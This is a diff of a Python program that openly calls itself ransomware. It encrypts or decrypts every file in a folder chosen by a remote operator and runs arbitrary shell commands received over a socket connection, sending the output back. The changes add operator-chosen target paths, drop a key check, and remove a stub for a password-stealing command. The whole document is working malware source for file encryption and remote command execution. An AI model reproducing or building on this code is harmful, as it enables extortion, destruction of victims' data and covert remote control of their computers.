@@ -2,7 +2,6 @@ import socket
 import subprocess
 import os
 import time
-import os
 import base64
 import tkinter as tk
 
@@ -10,14 +9,6 @@ class Ransomware:
     
     def __init__(self):
         self._isencrypted = False
-        self.path = os.path.expanduser("~/Desktop/New")
-
-    @property
-    def key(self):
-        return "SGS_virus"
-    
-    def obtain_key(self):
-        return input("Please enter a key: ")
 
     def encrypt_file(self, filename):
         try:
@@ -54,7 +45,6 @@ class Ransomware:
     def encrypt_files_in_folder(self, path):
         num_encrypted_files = 0
         files = self.get_files_in_folder(path)
-        print("file amount= "+ str(len(files)))
         for file in files:
             self.encrypt_file(file)
             num_encrypted_files += 1
@@ -64,11 +54,6 @@ class Ransomware:
         return num_encrypted_files
 
     def decrypt_files_in_folder(self, path):
-        # key = self.obtain_key()
-        # if key != self.key:
-        #     print('Wrong key!')
-        #     return
-
         files = self.get_files_in_folder(path)
 
         for file in files:
@@ -93,18 +78,21 @@ class Ransomware:
         root.bind("<Escape>", lambda e: root.destroy())  # Exit on pressing Esc
         root.mainloop()
 
-    def execute_encryption(self, force = False):
+    def execute_encryption(self ,path ,force = False):
+        if not path:
+            return "insert path"
         if not self._isencrypted or force:
-            encrypted_count = self.encrypt_files_in_folder(self.path)
-            print(f'Number of encrypted files: {encrypted_count}')
+            self.encrypt_files_in_folder(path)
             self._isencrypted = True
             return "Files encrypted successfuly"
         else:
             return "Files already encrytpted"
             
-    def execute_decryption(self, force = False):
+    def execute_decryption(self,path, force = False):
+        if not path:
+            return "insert path"
         if self._isencrypted or force:
-            self.decrypt_files_in_folder(self.path)
+            self.decrypt_files_in_folder(path)
             self._isencrypted = False
             return "Files decrypted successfuly"
         else:
@@ -126,25 +114,22 @@ with socket.socket() as soc:
 
         is_connected = True
         rans = Ransomware()
-        # result = "no output"
+        result = "no output"
         while True:
             command = soc.recv(256).decode()
             if command.lower() == "q":
                 break 
             if command[:7] == "encrypt":
-                if command[8:] == "-f":
-                    result = rans.execute_encryption(force = True)
+                if command[8:10] == "-f":
+                    result = rans.execute_encryption(command[11:],force = True)
                 else:
-                    result = rans.execute_encryption()
+                    result = rans.execute_encryption(command[8:])
                 
             elif command[:7] == "decrypt":
-                if command[8:] == "-f":
-                    result = rans.execute_decryption(force = True)
+                if command[8:10] == "-f":
+                    result = rans.execute_decryption(command[11:], force = True)
                 else:
-                    result = rans.execute_decryption()
-            elif command == "steal passwords":
-                #run password_stealing
-                pass
+                    result = rans.execute_decryption(command[8:])
             else:
                 if command[:2] == "cd" and len(command) > 2:
                     try:
@@ -159,5 +144,7 @@ with socket.socket() as soc:
                     command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE
                 )
                 result = process.stdout + process.stderr
-                soc.send(result or "No output".encodes())
+            if isinstance(result, str):                
+                result = result.encode()
+            soc.send(result or "No output".encode())
     
